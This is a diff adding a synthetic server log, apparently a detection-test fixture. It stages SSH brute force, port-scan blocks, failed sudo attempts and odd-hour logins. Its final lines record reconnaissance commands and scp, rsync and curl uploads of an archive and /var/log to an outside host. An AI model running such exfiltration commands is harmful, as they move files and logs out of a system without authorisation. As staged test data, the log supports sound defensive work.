@@ -1,0 +1,35 @@
+2026-04-15T17:17:19 sshd[1201]: Failed password for invalid user socuser from 127.0.0.1 port 50101 ssh2
+2026-04-15T17:17:19 sshd[1202]: Failed password for invalid user socuser from 127.0.0.1 port 50102 ssh2
+2026-04-15T17:17:21 sshd[1203]: Failed password for invalid user socuser from 127.0.0.1 port 50103 ssh2
+2026-04-15T17:17:22 sshd[1204]: Failed password for invalid user socuser from 127.0.0.1 port 50104 ssh2
+2026-04-15T17:17:24 sshd[1205]: Failed password for invalid user socuser from 127.0.0.1 port 50105 ssh2
+2026-04-15T17:17:28 sshd[1206]: Accepted password for socuser from 127.0.0.1 port 50106 ssh2
+2026-04-15T17:18:00 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=127.0.0.1 DST=10.0.0.10 PROTO=TCP SPT=44001 DPT=22
+2026-04-15T17:18:03 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=127.0.0.1 DST=10.0.0.10 PROTO=TCP SPT=44002 DPT=80
+2026-04-15T17:18:05 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=127.0.0.1 DST=10.0.0.10 PROTO=TCP SPT=44003 DPT=443
+2026-04-15T17:18:08 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=127.0.0.1 DST=10.0.0.10 PROTO=TCP SPT=44004 DPT=3306
+2026-04-15T17:18:12 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC=127.0.0.1 DST=10.0.0.10 PROTO=TCP SPT=44005 DPT=8080
+2026-04-15T17:19:00 sudo: socuser : TTY=pts/0 ; PWD=/home/socuser ; USER=root ; COMMAND=/usr/bin/id
+2026-04-15T17:20:00 sshd[1207]: Accepted password for analyst from 192.168.1.10 port 50107 ssh2
+2026-04-15T17:21:00 sshd[1208]: Accepted password for analyst from 203.0.113.77 port 50108 ssh2
+2026-04-15T17:21:30 sudo: analyst : TTY=pts/1 ; PWD=/home/analyst ; USER=root ; COMMAND=/usr/bin/whoami
+2026-04-15T18:00:00 sshd[1301]: Failed password for invalid user admin from 198.51.100.23 port 50201 ssh2
+2026-04-15T18:00:05 sshd[1302]: Failed password for invalid user test from 198.51.100.23 port 50202 ssh2
+2026-04-15T18:00:10 sshd[1303]: Failed password for invalid user oracle from 198.51.100.23 port 50203 ssh2
+2026-04-15T18:00:15 sshd[1304]: Failed password for invalid user postgres from 198.51.100.23 port 50204 ssh2
+2026-04-15T18:05:00 sudo: pam_unix(sudo:auth): authentication failure; logname= uid=1000 euid=0 tty=/dev/pts/2 ruser= rhost= user=analyst
+2026-04-15T18:05:10 sudo: pam_unix(sudo:auth): authentication failure; logname= uid=1000 euid=0 tty=/dev/pts/2 ruser= rhost= user=analyst
+2026-04-15T18:05:20 sudo: pam_unix(sudo:auth): authentication failure; logname= uid=1000 euid=0 tty=/dev/pts/2 ruser= rhost= user=analyst
+2026-04-15T09:00:00 sshd[1401]: Accepted password for nightowl from 192.168.1.20 port 50301 ssh2
+2026-04-15T09:15:00 sshd[1402]: Accepted password for nightowl from 192.168.1.20 port 50302 ssh2
+2026-04-15T09:30:00 sshd[1403]: Accepted password for nightowl from 192.168.1.20 port 50303 ssh2
+2026-04-15T23:45:00 sshd[1404]: Accepted password for nightowl from 192.168.1.20 port 50304 ssh2
+2026-04-15T23:50:00 sshd[1501]: Accepted password for operator from 10.0.0.5 port 50401 ssh2
+2026-04-15T23:50:20 sshd[1502]: Accepted password for operator from 198.51.100.99 port 50402 ssh2
+2026-04-15T23:51:00 bash[1601]: operator: COMMAND=whoami
+2026-04-15T23:51:05 bash[1602]: operator: COMMAND=id
+2026-04-15T23:51:10 bash[1603]: operator: COMMAND=uname -a
+2026-04-15T23:51:15 bash[1604]: operator: COMMAND=netstat -tulpn
+2026-04-15T23:52:00 bash[1701]: operator: COMMAND=scp /tmp/archive.tar.gz backup@203.0.113.10:/drop/
+2026-04-15T23:52:20 bash[1702]: operator: COMMAND=rsync -az /var/log/ backup@203.0.113.10:/drop/logs/
+2026-04-15T23:52:40 OUTBOUND_TRANSFER user=operator SRC=10.0.0.5 DST=203.0.113.10 PROTO=TCP DPT=443 COMMAND=curl -T /tmp/archive.tar.gz https://203.0.113.10/upload
